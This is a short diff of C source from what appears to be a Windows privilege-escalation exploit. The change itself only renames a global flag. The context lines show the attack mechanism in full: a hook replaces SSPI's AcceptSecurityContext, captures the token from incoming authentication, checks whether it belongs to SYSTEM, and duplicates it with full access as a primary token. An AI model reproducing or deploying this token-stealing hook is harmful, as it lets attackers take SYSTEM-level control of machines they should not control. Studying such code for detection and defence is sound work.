@@ -11,7 +11,7 @@ extern HANDLE g_hEventTokenStolen;
 extern HANDLE g_hEventAuthTriggered;
 extern HANDLE g_hTokenStolenPrimary;
 extern HANDLE g_hTokenStolenSecondary;
-extern BOOL g_SystemTokenStolen;
+extern BOOL g_systemTokenStolen;
 wchar_t* g_Clsid;
 
 int IsTokenSystem(HANDLE tok, wchar_t* clsid);
@@ -26,7 +26,7 @@ SECURITY_STATUS AcceptSecurityContextHook(PCredHandle phCredential, PCtxtHandle 
 		QuerySecurityContextToken(phContext, &g_hTokenStolenSecondary);
 		if (IsTokenSystem(g_hTokenStolenSecondary, g_Clsid)) {
 			DuplicateTokenEx(g_hTokenStolenSecondary, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &g_hTokenStolenPrimary);
-			g_SystemTokenStolen = TRUE;
+			g_systemTokenStolen = TRUE;
 		}
 		SetEvent(g_hEventTokenStolen);
 	}
@@ -37,7 +37,7 @@ void HookSSPIForTokenStealing(wchar_t *clsid) {
 	g_Clsid = clsid;
 	g_hTokenStolenPrimary = NULL;
 	g_hTokenStolenSecondary = NULL;
-	g_SystemTokenStolen = FALSE;
+	g_systemTokenStolen = FALSE;
 	PSecurityFunctionTableW table = InitSecurityInterfaceW();
 	table->AcceptSecurityContext = AcceptSecurityContextHook;
 }
